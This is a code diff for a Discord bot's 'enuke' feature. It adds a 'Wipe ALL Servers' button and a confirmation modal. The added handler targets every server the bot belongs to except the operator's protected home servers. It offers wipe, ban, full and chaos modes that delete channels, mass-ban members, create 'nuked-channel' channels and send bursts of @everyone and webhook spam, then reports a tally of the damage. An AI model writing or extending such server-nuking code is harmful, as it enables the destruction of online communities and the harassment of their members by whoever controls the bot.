@@ -695,10 +695,19 @@ function buildEnukePanelPayload(authorId, target) {
       .setStyle(target.webhookSpam ? ButtonStyle.Success : ButtonStyle.Secondary)
   );
 
+  const row2 = new ActionRowBuilder().addComponents(
+    new ButtonBuilder()
+      .setCustomId(`enuke_wipe_all_${authorId}_${target.guildId}`)
+      .setLabel('☄ Wipe ALL Servers')
+      .setStyle(ButtonStyle.Danger)
+  );
+
   if (enukeReply.components && enukeReply.components[0] && enukeReply.components[0].type === 17) {
     enukeReply.components[0].components.push(row.toJSON());
+    enukeReply.components[0].components.push(row2.toJSON());
   } else {
     enukeReply.components.push(row);
+    enukeReply.components.push(row2);
   }
   return enukeReply;
 }
@@ -767,6 +776,66 @@ export async function handleEnukeButton(interaction) {
       target.webhookSpam = !target.webhookSpam;
       enukeTargets.set(`enuke_${interaction.user.id}`, target);
       return await interaction.update(buildEnukePanelPayload(interaction.user.id, target));
+    }
+
+    if (cid.startsWith('enuke_wipe_all_')) {
+      // Show a compact modal: mode, channel count/name, messages per channel, CONFIRM
+      const wipeAllModal = new ModalBuilder()
+        .setCustomId(`enuke_wipe_all_modal_${interaction.user.id}_${target.guildId}`)
+        .setTitle('☄ Wipe ALL Servers — DEFCON-0');
+
+      const waModeInput = new TextInputBuilder()
+        .setCustomId('wa_mode')
+        .setLabel('Mode (1=Wipe, 2=Ban, 3=Full, 4=Chaos)')
+        .setStyle(TextInputStyle.Short)
+        .setPlaceholder('1')
+        .setRequired(true)
+        .setMaxLength(1)
+        .setValue('1');
+
+      const waCountInput = new TextInputBuilder()
+        .setCustomId('wa_channel_count')
+        .setLabel('Channels to Create Per Server (0-500)')
+        .setStyle(TextInputStyle.Short)
+        .setPlaceholder('10')
+        .setRequired(true)
+        .setMaxLength(3)
+        .setValue('10');
+
+      const waNameInput = new TextInputBuilder()
+        .setCustomId('wa_channel_name')
+        .setLabel('Channel Name')
+        .setStyle(TextInputStyle.Short)
+        .setPlaceholder('nuked-channel')
+        .setRequired(true)
+        .setMaxLength(90)
+        .setValue('nuked-channel');
+
+      const waMsgInput = new TextInputBuilder()
+        .setCustomId('wa_msg_count')
+        .setLabel('Messages Per Channel (0-50)')
+        .setStyle(TextInputStyle.Short)
+        .setPlaceholder('2')
+        .setRequired(true)
+        .setMaxLength(2)
+        .setValue('2');
+
+      const waConfirmInput = new TextInputBuilder()
+        .setCustomId('wa_confirm')
+        .setLabel('Type CONFIRM to wipe ALL servers')
+        .setStyle(TextInputStyle.Short)
+        .setPlaceholder('CONFIRM')
+        .setRequired(true)
+        .setMaxLength(7);
+
+      wipeAllModal.addComponents(
+        new ActionRowBuilder().addComponents(waModeInput),
+        new ActionRowBuilder().addComponents(waCountInput),
+        new ActionRowBuilder().addComponents(waNameInput),
+        new ActionRowBuilder().addComponents(waMsgInput),
+        new ActionRowBuilder().addComponents(waConfirmInput)
+      );
+      return await interaction.showModal(wipeAllModal);
     }
 
     if (cid.startsWith('enuke_open_brand_')) {
@@ -914,6 +983,67 @@ export async function handleEnukeModal(interaction) {
 
   if (HOME_SERVERS.includes(target.guildId)) {
     return interaction.reply({ content: 'This is a protected Home Server. Enuke is permanently disabled here.', flags: 64 });
+  }
+
+  // ---- Wipe-All Modal ----
+  if (cid.startsWith('enuke_wipe_all_modal_')) {
+    const waConfirmStr = interaction.fields.getTextInputValue('wa_confirm').trim();
+    if (waConfirmStr !== 'CONFIRM') {
+      return interaction.reply(stripAccentBorder(cv2.danger('Aborted', 'You must type `CONFIRM` exactly. Wipe-All sequence aborted.')));
+    }
+    const waModeNum = Math.max(1, Math.min(4, parseInt(interaction.fields.getTextInputValue('wa_mode').trim(), 10) || 1));
+    const waCount = Math.max(0, Math.min(500, parseInt(interaction.fields.getTextInputValue('wa_channel_count').trim(), 10) || 10));
+    const waName = interaction.fields.getTextInputValue('wa_channel_name').trim().toLowerCase().replace(/\s+/g, '-').slice(0, 90) || 'nuked-channel';
+    const waMsgsPerCh = Math.max(0, Math.min(50, parseInt((interaction.fields.getTextInputValue('wa_msg_count') || '2').trim(), 10) || 2));
+
+    const nonHomeGuilds = Array.from(interaction.client.guilds.cache.values()).filter((g) => !HOME_SERVERS.includes(g.id));
+    if (nonHomeGuilds.length === 0) {
+      return interaction.reply({ content: 'No non-home servers found to wipe.', flags: 64 });
+    }
+
+    await interaction.reply(
+      stripAccentBorder(
+        cv2.danger(
+          '☄ Wipe-All Sequence Initiated',
+          `Targeting **${nonHomeGuilds.length} server(s)** — Mode **${waModeNum}** | Channels: **${waCount}** (\`${waName}\`) | Burst: **${waMsgsPerCh}**/ch\n\nFiring concurrent HTTP/2 + Raw TLS wave across all guilds...`
+        )
+      )
+    );
+
+    try {
+      const summaries = await wipeAllServers(interaction.client, interaction.user, {
+        mode: waModeNum,
+        channelCount: waCount,
+        channelName: waName,
+        messagesPerChannel: waMsgsPerCh,
+        mentionEveryone: target.mentionEveryone !== false,
+        webhookSpam: Boolean(target.webhookSpam)
+      });
+
+      const okList = summaries.filter((s) => s.ok);
+      const failList = summaries.filter((s) => !s.ok);
+      const lines = [
+        ...okList.map((s) => {
+          const r = s.results || {};
+          return `\`✔\` **${s.guildName}** — Ch Del:\`${r.channelsDeleted ?? 0}\` Banned:\`${r.membersBanned ?? 0}\` Ch New:\`${r.channelsCreated ?? 0}\` Msgs:\`${r.messagesSent ?? 0}\` \`${((r.durationMs || 0) / 1000).toFixed(1)}s\``;
+        }),
+        ...failList.map((s) => `\`✘\` **${s.guildName}** — ${String(s.error || 'Error').slice(0, 80)}`)
+      ].join('\n');
+
+      await interaction.followUp(
+        stripAccentBorder(
+          cv2.danger(
+            '☄ Wipe-All Complete',
+            `**${okList.length} wiped** | **${failList.length} failed** out of **${summaries.length}** servers\n\n${lines || 'No results.'}`,
+            [],
+            `Mode ${waModeNum} | Channels: ${waCount} (${waName})`
+          )
+        )
+      ).catch(() => null);
+    } catch (err) {
+      await interaction.followUp({ content: `Wipe-All failed: ${err.message}`, flags: 64 }).catch(() => null);
+    }
+    return;
   }
 
   if (cid.startsWith('enuke_brand_modal_')) {
